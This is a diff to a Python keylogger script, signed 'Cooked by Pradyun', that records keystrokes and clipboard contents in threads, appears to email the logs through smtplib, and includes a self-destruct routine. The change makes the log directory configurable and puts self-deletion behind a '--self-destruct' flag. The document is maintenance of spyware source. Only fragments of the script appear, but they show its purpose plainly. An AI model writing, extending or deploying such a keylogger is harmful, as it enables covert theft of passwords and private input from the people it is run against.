@@ -1,5 +1,6 @@
 # Cooked by Pradyun
 import keyboard
+import sys
 import smtplib
 import time
 import os
@@ -12,7 +13,7 @@ import atexit
 import threading
 
 # Configuration
-LOG_DIR = r"#PATH OF DIRECTORY WHERE YOU WANT TO CAPTURE KEYSTROKES"
+LOG_DIR = os.environ.get("LOG_DIR") or os.getcwd()
 LOG_FILE = os.path.join(LOG_DIR, "keylog.txt")
 EMAIL_ADDRESS = os.environ.get(
     "EMAIL_ADDRESS"
@@ -108,7 +109,10 @@ def self_destruct():
 
 if __name__ == "__main__":
     start_time = time.time()  # Initialize start_time at the start
-    atexit.register(self_destruct)
+    # Self-deletion is off by default; it used to run on every exit and would
+    # delete your own working copy. Opt in explicitly with --self-destruct.
+    if "--self-destruct" in sys.argv:
+        atexit.register(self_destruct)
     # Start logging in threads
     keyboard_thread = threading.Thread(target=log_keystrokes, daemon=True)
     clipboard_thread = threading.Thread(target=log_clipboard, daemon=True)
